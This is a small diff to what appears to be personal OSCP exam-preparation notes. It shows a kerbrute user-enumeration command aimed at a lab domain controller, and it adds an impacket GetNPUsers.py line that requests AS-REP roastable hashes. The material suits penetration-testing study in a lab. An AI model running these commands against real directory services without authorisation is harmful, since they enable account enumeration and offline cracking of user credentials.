@@ -90,6 +90,9 @@ https://github.com/WDavid404/OSCP/issues/5#issuecomment-2009579377
 ```
 ~/Downloads/OSCP-Tools/kerbrute/kerbrute_linux_arm64  userenum --domain "hutch.offsec" --dc 192.168.169.165   /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100 
 
+
+/usr/share/doc/python3-impacket/examples/GetNPUsers.py <DC1>.<DC2>/ -dc-ip $IP -request
+
 ```
 
 
